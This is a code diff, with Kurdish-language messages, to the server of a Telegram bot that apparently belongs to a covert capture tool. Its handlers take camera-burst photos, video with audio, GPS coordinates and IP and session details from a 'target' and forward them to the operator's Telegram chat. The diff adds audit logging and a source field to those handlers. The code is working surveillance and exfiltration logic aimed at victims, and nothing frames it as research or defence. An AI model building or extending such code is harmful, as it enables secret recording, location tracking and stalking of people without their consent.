             encoded = video_data.split(",", 1)[1]
             video_bytes = base64.b64decode(encoded)
             video_file = BufferedInputFile(video_bytes, filename=f"secure_stream.{ext}")
+            record_audit_event("VIDEO_UPLOADED", owner, f"source={source}, mime={mime}, bytes={len(video_bytes)}")
             await bot.send_video(
                 chat_id=owner, 
                 video=video_file, 
-                caption="🚨 **ڤیدیۆ، وێنە و دەنگی ڕوونی ئامانج بە سەرکەوتوویی تۆمارکرا و نێردرا!**"
+                caption=f"🚨 **ڤیدیۆ، وێنە و دەنگی ڕوونی ئامانج بە سەرکەوتوویی تۆمارکرا و نێردرا!**\n📂 **سەرچاوە:** `{source}`"
             )
     except Exception as e:
         logging.error(f"Video upload error: {e}")
@@ -1285,14 +1445,16 @@ async def upload_photo(request):
         shot_index = data.get('shot_index')
         shot_total = data.get('shot_total')
         captured_at = data.get('captured_at', '')
+        source = data.get('source', 'camera_burst')
         if image_data and "," in image_data:
             img_bytes = base64.b64decode(image_data.split(",", 1)[1])
             photo_file = BufferedInputFile(img_bytes, filename="cam_shot.jpg")
-            extra_info = ""
+            extra_info = f"\n📂 **سەرچاوە:** `{source}`"
             if shot_index and shot_total:
                 extra_info += f"\n🔢 **ژمارە:** `{shot_index}/{shot_total}`"
             if captured_at:
                 extra_info += f"\n🕒 **کات:** `{captured_at}`"
+            record_audit_event("PHOTO_UPLOADED", owner, f"source={source}, shot={shot_index}/{shot_total}, bytes={len(img_bytes)}")
             await bot.send_photo(
                 chat_id=owner, 
                 photo=photo_file, 
@@ -1307,6 +1469,7 @@ async def save_location(request):
     lon = request.query.get('lon')
     owner = int(request.query.get('owner', ADMIN_ID))
     if lat and lon:
+        record_audit_event("GPS_SAVED", owner, f"lat={lat}, lon={lon}")
         await bot.send_location(chat_id=owner, latitude=float(lat), longitude=float(lon))
         await bot.send_message(chat_id=owner, text=f"📍 **شوێنی جوگرافی GPS (گۆگڵ ماپ):**\nپانی: `{lat}`\nدرێژی: `{lon}`\n🌐 [ببینە لە سەر نەخشە](https://maps.google.com/?q={lat},{lon})")
     return web.json_response({"status": "ok"})
@@ -1322,6 +1485,7 @@ async def session_summary(request):
         photos_sent = data.get('photosSent', 0)
         media = data.get('media', 'None')
         redirect_target = data.get('redirectTarget', '')
+        record_audit_event("SESSION_SUMMARY", owner, f"mode={mode}, photos={photos_sent}, media={media}, ip={ip}")
         await bot.send_message(
             chat_id=owner,
             text=(
